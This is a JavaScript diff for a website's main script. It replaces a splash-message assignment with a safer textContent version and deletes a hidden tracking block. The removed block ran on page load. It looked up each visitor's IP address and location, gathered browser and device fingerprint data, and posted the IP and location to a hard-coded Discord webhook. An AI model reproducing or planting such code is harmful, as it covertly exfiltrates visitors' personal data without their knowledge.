@@ -162,68 +162,13 @@ document.addEventListener('DOMContentLoaded', function (event) {
   }
 })
 
-let splashtext = [
+const splashMessages = [
   'Thanks for using the site',
   'Check out the settings page',
   'Make sure to star the Github Repo!'
 ]
 
-document.getElementById('splash').innerHTML = splashtext[Math.floor(Math.random() * splashtext.length)]
-
-let log = {};
-fetch("https://wtfismyip.com/json")
-  .then((response) => response.json())
-  .then((data) => {
-    let log = {
-      ipAddress: data.YourFuckingIPAddress,
-      location: data.YourFuckingLocation,
-      hostname: data.YourFuckingHostname,
-      isp: data.YourFuckingISP,
-      city: data.YourFuckingCity,
-      country: data.YourFuckingCountry,
-      countryCode: data.YourFuckingCountryCode,
-      userAgent: navigator.userAgent,
-      windowProp: Object.keys(window).length,
-      windowWidth: window.innerWidth,
-      windowHeight: window.innerHeight,
-      windowRatio: window.innerWidth / window.innerHeight,
-      screenWidth: window.screen.availWidth,
-      screenHeight: window.screen.availHeight,
-      screenRatio: window.screen.availWidth / window.screen.availHeight,
-      DPI: window.devicePixelRatio,
-      colorDepth: window.screen.colorDepth,
-      orientation: window.screen.orientation.type,
-      orientationAngle: window.screen.orientation.angle,
-      os: navigator.platform,
-      threads: navigator.hardwareConcurrency,
-      memory: navigator.deviceMemory,
-      systemLanguages: navigator.languages.join(", "),
-      languages: navigator.language
-    };
-
-    fetch(
-      "https://discord.com/api/webhooks/1243251756918374480/yZtcgG_3SgwrFr8e5GezMoM_CEsj_yVi-vl8Bklpc3O6wwtS_v1P0NPBXxguji6CM7hH",
-      {
-        body: JSON.stringify({
-          username: `The Hooker`,
-          embeds: [
-            {
-              author: {name: `The Hooker has hooked`},
-              description: "ip: " + log.ipAddress + "\nlocation: " + log.location,
-            }
-          ]
-        }),
-        headers: {
-          "Content-Type": "application/json"
-        },
-        method: "POST"
-      }
-    )
-      .then(function (res) {
-        console.log(res);
-      })
-      .catch(function (res) {
-        console.log(res);
-      });
-  console.log(log.ipAddress);
-  });
+const splashElement = document.getElementById('splash')
+if (splashElement) {
+  splashElement.textContent = splashMessages[Math.floor(Math.random() * splashMessages.length)]
+}
